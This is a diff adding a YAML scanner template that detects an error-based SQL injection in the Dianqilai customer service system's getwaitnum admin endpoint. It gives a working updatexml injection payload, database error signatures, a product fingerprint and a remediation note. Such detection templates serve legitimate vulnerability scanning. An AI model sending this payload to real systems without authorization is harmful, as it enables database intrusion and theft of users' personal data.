@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0288
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /admin/event/getwaitnum
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: business_id[]=exp&business_id[]=+and+updatexml(1,concat(0x7e,md5(0x5c)),1)&groupid=1
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 点企来客服系统getwaitnum存在sql注入漏洞
+    Description: |-
+      点企来客服系统getwaitnum存在sql注入漏洞，攻击者未经授权可以访问数据库中的数据，盗取用户的隐私以及个人信息，造成用户的信息泄露。
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：body="layui-form-item" && body="/admin/login/check.html"
+  en:
+    Name: Dianqilai Customer Service System getwaitnum SQL Injection Vulnerability
+    Description: |-
+      The Dianqilai customer service system getwaitnum has a SQL injection vulnerability; an unauthorized attacker can access data in the database, steal user privacy and personal information, and cause user information leakage.
+      The injected payload makes the database raise an error; it is judged when the response body shows database error signatures — the error indicates the injected content reached the SQL syntax layer and the application does not suppress errors.
+      Does not hit when the application uses a unified error page or disables verbose errors (use boolean-based or time-based blind templates instead); the error signature list can be extended or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable verbose database error output and return a unified error page in production.
+    AffectedProducts: 'Fingerprint: body="layui-form-item" && body="/admin/login/check.html"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/unbf6JO5U9OAqdVq8YFbuQ
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
